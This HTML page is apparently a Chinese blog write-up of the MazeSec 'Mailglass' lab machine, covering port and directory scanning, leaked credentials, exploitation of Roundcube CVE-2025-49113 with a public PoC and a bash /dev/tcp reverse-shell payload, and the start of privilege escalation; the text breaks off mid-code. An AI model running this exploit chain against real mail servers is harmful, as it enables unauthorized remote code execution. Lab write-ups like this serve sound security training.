@@ -1,0 +1,1030 @@
+<!DOCTYPE html>
+<html lang="zh-cn" dir="ltr">
+    <head><meta charset='utf-8'>
+<meta name='viewport' content='width=device-width, initial-scale=1'><meta name='description' content="Mailglass 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口探测 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+<title>MazeSec Mailglass</title>
+
+<link rel='canonical' href='https://Sp1ke-sec.github.io/p/mazesec-mailglass/'>
+
+<link rel="stylesheet" href="/scss/style.min.3dc2b87862416cdfa498393fe10f71a7856c63450472efbab1e94150643be501.css"><meta property='og:title' content="MazeSec Mailglass">
+<meta property='og:description' content="Mailglass 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口探测 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+<meta property='og:url' content='https://Sp1ke-sec.github.io/p/mazesec-mailglass/'>
+<meta property='og:site_name' content='Sp1ke-sec 安全博客'>
+<meta property='og:type' content='article'><meta property='article:section' content='Post' /><meta property='article:published_time' content='2026-12-03T16:22:55&#43;08:00'/><meta property='article:modified_time' content='2026-12-03T16:22:55&#43;08:00'/>
+<meta name="twitter:title" content="MazeSec Mailglass">
+<meta name="twitter:description" content="Mailglass 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口探测 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+    <link rel="shortcut icon" href="/favicon.ico" />
+
+  
+
+
+    </head>
+    <body class="
+    article-page
+    ">
+    <script>
+        (function() {
+            const colorSchemeKey = 'StackColorScheme';
+            if(!localStorage.getItem(colorSchemeKey)){
+                localStorage.setItem(colorSchemeKey, "auto");
+            }
+        })();
+    </script><script>
+    (function() {
+        const colorSchemeKey = 'StackColorScheme';
+        const colorSchemeItem = localStorage.getItem(colorSchemeKey);
+        const supportDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches === true;
+
+        if (colorSchemeItem == 'dark' || colorSchemeItem === 'auto' && supportDarkMode) {
+            
+
+            document.documentElement.dataset.scheme = 'dark';
+        } else {
+            document.documentElement.dataset.scheme = 'light';
+        }
+    })();
+</script>
+<div class="container main-container flex on-phone--column extended"><aside class="sidebar left-sidebar sticky ">
+    <button class="hamburger hamburger--spin" type="button" id="toggle-menu" aria-label="切换菜单">
+        <span class="hamburger-box">
+            <span class="hamburger-inner"></span>
+        </span>
+    </button>
+
+    <header>
+        
+            
+            <figure class="site-avatar">
+                <a href="/">
+                
+                    
+                    
+                    
+                        
+                        <img src="/img/avatar_hu1489495842607495246.jpg" width="300"
+                            height="300" class="site-logo" loading="lazy" alt="Avatar">
+                    
+                
+                </a>
+                
+                    <span class="emoji">🚭</span>
+                
+            </figure>
+            
+        
+        
+        <div class="site-meta">
+            <h1 class="site-name"><a href="/">Sp1ke-sec 安全博客</a></h1>
+            <h2 class="site-description">这里是 Sp1ke-sec</h2>
+        </div>
+    </header><ol class="menu-social">
+            
+                <li>
+                    <a 
+                        href='https://github.com/Sp1ke-sec'
+                        target="_blank"
+                        title="GitHub"
+                        rel="me"
+                    >
+                        
+                        
+                            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-brand-github" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z" fill="none"/>
+  <path d="M9 19c-4.3 1.4 -4.3 -2.5 -6 -3m12 5v-3.5c0 -1 .1 -1.4 -.5 -2c2.8 -.3 5.5 -1.4 5.5 -6a4.6 4.6 0 0 0 -1.3 -3.2a4.2 4.2 0 0 0 -.1 -3.2s-1.1 -.3 -3.5 1.3a12.3 12.3 0 0 0 -6.2 0c-2.4 -1.6 -3.5 -1.3 -3.5 -1.3a4.2 4.2 0 0 0 -.1 3.2a4.6 4.6 0 0 0 -1.3 3.2c0 4.6 2.7 5.7 5.5 6c-.6 .6 -.6 1.2 -.5 2v3.5" />
+</svg>
+
+
+
+                        
+                    </a>
+                </li>
+            
+        </ol><ol class="menu" id="main-menu">
+        
+        
+        
+        <li >
+            <a href='/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-home" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <polyline points="5 12 3 12 12 3 21 12 19 12" />
+  <path d="M5 12v7a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-7" />
+  <path d="M9 21v-6a2 2 0 0 1 2 -2h2a2 2 0 0 1 2 2v6" />
+</svg>
+
+
+
+                
+                <span>主页</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%85%B3%E4%BA%8E/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-user" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="7" r="4" />
+  <path d="M6 21v-2a4 4 0 0 1 4 -4h4a4 4 0 0 1 4 4v2" />
+</svg>
+
+
+
+                
+                <span>关于</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/archives/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-archive" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <rect x="3" y="4" width="18" height="4" rx="2" />
+  <path d="M5 8v10a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-10" />
+  <line x1="10" y1="12" x2="14" y2="12" />
+</svg>
+
+
+
+                
+                <span>归档</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/search/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-search" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="10" cy="10" r="7" />
+  <line x1="21" y1="21" x2="15" y2="15" />
+</svg>
+
+
+
+                
+                <span>搜索</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%8F%8B%E6%83%85%E9%93%BE%E6%8E%A5/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-link" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M10 14a3.5 3.5 0 0 0 5 0l4 -4a3.5 3.5 0 0 0 -5 -5l-.5 .5" />
+  <path d="M14 10a3.5 3.5 0 0 0 -5 0l-4 4a3.5 3.5 0 0 0 5 5l.5 -.5" />
+</svg>
+
+
+
+                
+                <span>友情链接</span>
+            </a>
+        </li>
+        
+        <li class="menu-bottom-section">
+            <ol class="menu">
+
+                
+                    <li id="dark-mode-toggle">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-left" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="8" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-right" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="16" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <span>暗色模式</span>
+                    </li>
+                
+            </ol>
+        </li>
+    </ol>
+</aside>
+
+    <aside class="sidebar right-sidebar sticky">
+        
+            
+                
+    <section class="widget archives">
+        <div class="widget-icon">
+            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-hash" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <line x1="5" y1="9" x2="19" y2="9" />
+  <line x1="5" y1="15" x2="19" y2="15" />
+  <line x1="11" y1="4" x2="7" y2="20" />
+  <line x1="17" y1="4" x2="13" y2="20" />
+</svg>
+
+
+
+        </div>
+        <h2 class="widget-title section-title">目录</h2>
+        
+        <div class="widget--toc">
+            <nav id="TableOfContents">
+  <ol>
+    <li><a href="#信息收集">信息收集</a>
+      <ol>
+        <li><a href="#端口探测">端口探测</a></li>
+        <li><a href="#web-探测">Web 探测</a></li>
+      </ol>
+    </li>
+    <li><a href="#立足点">立足点</a></li>
+    <li><a href="#提权">提权</a></li>
+  </ol>
+</nav>
+        </div>
+    </section>
+
+            
+        
+    </aside>
+
+
+            <main class="main full-width">
+    <article class="main-article">
+    <header class="article-header">
+
+    <div class="article-details">
+    
+    <header class="article-category">
+        
+            <a href="/categories/mazesec/" style="background-color: #2a9d8f; color: #fff;">
+                MazeSec
+            </a>
+        
+            <a href="/categories/easy/" >
+                Easy
+            </a>
+        
+    </header>
+    
+
+    <div class="article-title-wrapper">
+        <h2 class="article-title">
+            <a href="/p/mazesec-mailglass/">MazeSec Mailglass</a>
+        </h2>
+    
+        
+    </div>
+
+    
+    
+    
+    
+    <footer class="article-time">
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-calendar-time" width="56" height="56" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M11.795 21h-6.795a2 2 0 0 1 -2 -2v-12a2 2 0 0 1 2 -2h12a2 2 0 0 1 2 2v4" />
+  <circle cx="18" cy="18" r="4" />
+  <path d="M15 3v4" />
+  <path d="M7 3v4" />
+  <path d="M3 11h16" />
+  <path d="M18 16.496v1.504l1 1" />
+</svg>
+                <time class="article-time--published">2026-12-03</time>
+            </div>
+        
+
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-clock" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <polyline points="12 7 12 12 15 15" />
+</svg>
+
+
+
+                <time class="article-time--reading">
+                    阅读时长: 3 分钟
+                </time>
+            </div>
+        
+    </footer>
+    
+
+    
+</div>
+
+</header>
+
+    <section class="article-content">
+    
+    
+    <h1 id="mailglass">Mailglass
+</h1><p>靶机来源：MazeSec</p>
+<p>作者：Sublarge</p>
+<p>系统：Linux</p>
+<p>难度：Easy</p>
+<h2 id="信息收集">信息收集
+</h2><h3 id="端口探测">端口探测
+</h3><p>使用 <code>Nmap</code> 进行端口扫描。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Mailglass<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nmap -Pn -sV -sC -T4 -p- 10.218.173.203
+</span></span><span class="line"><span class="cl">Starting Nmap 7.99 <span class="o">(</span> https://nmap.org <span class="o">)</span> at 2026-12-03 11:54 +0000
+</span></span><span class="line"><span class="cl">Nmap scan report <span class="k">for</span> localhost <span class="o">(</span>10.218.173.203<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Host is up <span class="o">(</span>0.0034s latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">Not shown: <span class="m">65533</span> closed tcp ports <span class="o">(</span>reset<span class="o">)</span>
+</span></span><span class="line"><span class="cl">PORT   STATE SERVICE VERSION
+</span></span><span class="line"><span class="cl">22/tcp open  ssh     OpenSSH 10.5 <span class="o">(</span>protocol 2.0<span class="o">)</span>
+</span></span><span class="line"><span class="cl">80/tcp open  http    Apache httpd <span class="o">(</span>PHP 8.4.26<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-server-header: Apache
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-title: Mailglass Webmail :: Welcome to Mailglass Webmail
+</span></span><span class="line"><span class="cl"><span class="p">|</span> http-robots.txt: <span class="m">1</span> disallowed entry 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_/it/
+</span></span><span class="line"><span class="cl">MAC Address: 08:00:27:BA:A2:40 <span class="o">(</span>Oracle VirtualBox virtual NIC<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span class="line"><span class="cl">Nmap <span class="k">done</span>: <span class="m">1</span> IP address <span class="o">(</span><span class="m">1</span> host up<span class="o">)</span> scanned in 15.65 seconds
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="web-探测">Web 探测
+</h3><p><code>Mailglass Webmail</code> 服务。</p>
+<p><img src="/p/mazesec-mailglass/assets/image-20261203195807484.png"
+	width="680"
+	height="541"
+	srcset="/p/mazesec-mailglass/assets/image-20261203195807484_hu760829170750507691.png 480w, /p/mazesec-mailglass/assets/image-20261203195807484_hu1886399544531283039.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261203195807484"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="125"
+		data-flex-basis="301px"
+	
+></p>
+<p>目录扫描。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Mailglass<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# gobuster dir -u http://10.218.173.203/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt -x txt,bak,php 
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl">Gobuster v3.8.2
+</span></span><span class="line"><span class="cl">by OJ Reeves <span class="o">(</span>@TheColonial<span class="o">)</span> <span class="p">&amp;</span> Christian Mehlmauer <span class="o">(</span>@firefart<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Url:                     http://10.218.173.203/
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Method:                  GET
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Threads:                 <span class="m">10</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Wordlist:                /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Negative Status codes:   <span class="m">404</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> User Agent:              gobuster/3.8.2
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Extensions:              txt,bak,php
+</span></span><span class="line"><span class="cl"><span class="o">[</span>+<span class="o">]</span> Timeout:                 <span class="nv">10s</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl">Starting gobuster in directory enumeration <span class="nv">mode</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl">index.php            <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 5328<span class="o">]</span>
+</span></span><span class="line"><span class="cl">it                   <span class="o">(</span>Status: 301<span class="o">)</span> <span class="o">[</span>Size: 273<span class="o">]</span> <span class="o">[</span>--&gt; http://10.218.173.203/it/<span class="o">]</span>
+</span></span><span class="line"><span class="cl">skins                <span class="o">(</span>Status: 301<span class="o">)</span> <span class="o">[</span>Size: 276<span class="o">]</span> <span class="o">[</span>--&gt; http://10.218.173.203/skins/<span class="o">]</span>
+</span></span><span class="line"><span class="cl">bin                  <span class="o">(</span>Status: 403<span class="o">)</span> <span class="o">[</span>Size: 239<span class="o">]</span>
+</span></span><span class="line"><span class="cl">plugins              <span class="o">(</span>Status: 301<span class="o">)</span> <span class="o">[</span>Size: 278<span class="o">]</span> <span class="o">[</span>--&gt; http://10.218.173.203/plugins/<span class="o">]</span>
+</span></span><span class="line"><span class="cl">program              <span class="o">(</span>Status: 301<span class="o">)</span> <span class="o">[</span>Size: 278<span class="o">]</span> <span class="o">[</span>--&gt; http://10.218.173.203/program/<span class="o">]</span>
+</span></span><span class="line"><span class="cl">temp                 <span class="o">(</span>Status: 403<span class="o">)</span> <span class="o">[</span>Size: 239<span class="o">]</span>
+</span></span><span class="line"><span class="cl">vendor               <span class="o">(</span>Status: 403<span class="o">)</span> <span class="o">[</span>Size: 239<span class="o">]</span>
+</span></span><span class="line"><span class="cl">config               <span class="o">(</span>Status: 403<span class="o">)</span> <span class="o">[</span>Size: 239<span class="o">]</span>
+</span></span><span class="line"><span class="cl">robots.txt           <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 45<span class="o">]</span>
+</span></span><span class="line"><span class="cl">logs                 <span class="o">(</span>Status: 403<span class="o">)</span> <span class="o">[</span>Size: 239<span class="o">]</span>
+</span></span><span class="line"><span class="cl">INSTALL              <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 12714<span class="o">]</span>
+</span></span><span class="line"><span class="cl">LICENSE              <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 35147<span class="o">]</span>
+</span></span><span class="line"><span class="cl">SQL                  <span class="o">(</span>Status: 403<span class="o">)</span> <span class="o">[</span>Size: 239<span class="o">]</span>
+</span></span><span class="line"><span class="cl">UPGRADING            <span class="o">(</span>Status: 200<span class="o">)</span> <span class="o">[</span>Size: 4657<span class="o">]</span>
+</span></span><span class="line"><span class="cl">public_html          <span class="o">(</span>Status: 301<span class="o">)</span> <span class="o">[</span>Size: 282<span class="o">]</span> <span class="o">[</span>--&gt; http://10.218.173.203/public_html/<span class="o">]</span>
+</span></span><span class="line"><span class="cl">Progress: <span class="m">350648</span> / <span class="m">350648</span> <span class="o">(</span>100.00%<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nv">Finished</span>
+</span></span><span class="line"><span class="cl"><span class="o">===============================================================</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="立足点">立足点
+</h2><p>访问 <code>/robots.txt</code>，得知有 <code>/it</code> 目录，查看。</p>
+<p><img src="/p/mazesec-mailglass/assets/image-20261203202701170.png"
+	width="2013"
+	height="1163"
+	srcset="/p/mazesec-mailglass/assets/image-20261203202701170_hu16004929994812111498.png 480w, /p/mazesec-mailglass/assets/image-20261203202701170_hu4739405578123377216.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261203202701170"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="173"
+		data-flex-basis="415px"
+	
+></p>
+<p>在 <code>/it/tickets/MG-1042.html</code> 中泄露了用户的凭证。</p>
+<p><img src="/p/mazesec-mailglass/assets/image-20261203202741630.png"
+	width="1196"
+	height="319"
+	srcset="/p/mazesec-mailglass/assets/image-20261203202741630_hu13920572126110495376.png 480w, /p/mazesec-mailglass/assets/image-20261203202741630_hu17119842537926982635.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261203202741630"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="374"
+		data-flex-basis="899px"
+	
+></p>
+<p>登录后，在主页右下角的 About 可知服务名和版本为 <code>Roundcube Webmail 1.6.10</code>。</p>
+<p><img src="/p/mazesec-mailglass/assets/image-20261203202209121.png"
+	width="919"
+	height="776"
+	srcset="/p/mazesec-mailglass/assets/image-20261203202209121_hu1858316545096804532.png 480w, /p/mazesec-mailglass/assets/image-20261203202209121_hu10492418209831581867.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261203202209121"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="118"
+		data-flex-basis="284px"
+	
+></p>
+<p>搜索相关 CVE，找到 <code>CVE-2025-49113</code>：<strong>Roundcube ≤ 1.6.10 通过 PHP 对象反序列化实现身份验证后远程代码执行</strong>。</p>
+<p>PoC：https://github.com/fearsoff-org/CVE-2025-49113/</p>
+<p>先监听 1234 端口。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">nc -lvnp <span class="m">1234</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>再执行反弹 Shell 的命令。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">php CVE-2025-49113.php http://10.218.173.203/ demo@mailglass.local demo12345 <span class="s1">&#39;bash -c &#34;bash -i &gt;&amp; /dev/tcp/10.218.173.70/1234 0&gt;&amp;1&#34;&#39;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>收到 Shell。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Mailglass<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nc -lvnp <span class="m">1234</span>     
+</span></span><span class="line"><span class="cl">listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">1234</span> ...
+</span></span><span class="line"><span class="cl">connect to <span class="o">[</span>10.218.173.70<span class="o">]</span> from <span class="o">(</span>UNKNOWN<span class="o">)</span> <span class="o">[</span>10.218.173.203<span class="o">]</span> <span class="m">57366</span>
+</span></span><span class="line"><span class="cl">bash: cannot <span class="nb">set</span> terminal process group <span class="o">(</span>2373<span class="o">)</span>: Not a tty
+</span></span><span class="line"><span class="cl">bash: no job control in this shell
+</span></span><span class="line"><span class="cl">Mailglass:/var/www/localhost/htdocs$
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>搜索 <code>user.txt</code> 文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">find / -name <span class="s2">&#34;user.txt&#34;</span> 2&gt;/dev/null
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>查看 user flag。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">Mailglass:/var/www$ cat /var/lib/mailglass/user.txt
+</span></span><span class="line"><span class="cl">flag<span class="o">{</span>user-442f14a6c64470e8a9a04893dcd118ba<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="提权">提权
+</h2><p>尝试常规提权手段无果。</p>
+<p>查看进程。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ps aux
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><img src="/p/mazesec-mailglass/assets/image-20261203212758548.png"
+	width="1239"
+	height="113"
+	srcset="/p/mazesec-mailglass/assets/image-20261203212758548_hu1629380738438645946.png 480w, /p/mazesec-mailglass/assets/image-20261203212758548_hu6656553030283395619.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261203212758548"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="1096"
+		data-flex-basis="2631px"
+	
+></p>
+<p>发现可疑文件 <code>/usr/local/bin/mailglass-indexer-loop</code>，但是没有读权限。</p>
+<p>查看 <code>/var/lib/mailglass/indexer</code> 下的文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">Mailglass:/var/lib/mailglass/indexer$ ls -la
+</span></span><span class="line"><span class="cl">ls -la
+</span></span><span class="line"><span class="cl">total <span class="m">16</span>
+</span></span><span class="line"><span class="cl">drwxr-xr-x <span class="m">3</span> root root   <span class="m">4096</span> Oct <span class="m">18</span> 12:39 .
+</span></span><span class="line"><span class="cl">drwxr-xr-x <span class="m">6</span> root root   <span class="m">4096</span> Oct <span class="m">18</span> 12:39 ..
+</span></span><span class="line"><span class="cl">drwxrwxr-x <span class="m">2</span> root apache <span class="m">4096</span> Oct <span class="m">18</span> 12:39 queue
+</span></span><span class="line"><span class="cl">-rw-r--r-- <span class="m">1</span> root root    <span class="m">787</span> Oct <span class="m">18</span> 12:55 run.php
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Mailglass:/var/lib/mailglass/indexer$ cat run.php
+</span></span><span class="line"><span class="cl">cat run.php
+</span></span><span class="line"><span class="cl">&lt;?php
+</span></span><span class="line"><span class="cl">// Mailglass audit indexer: refresh the free-text index <span class="k">for</span> the export.
+</span></span><span class="line"><span class="cl">// One pass per supervisor cycle. Queued messages are dropped into ./queue
+</span></span><span class="line"><span class="cl">// by the webmail importer and picked up here.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">$queue</span> <span class="o">=</span> <span class="s1">&#39;/var/lib/mailglass/indexer/queue&#39;</span><span class="p">;</span>
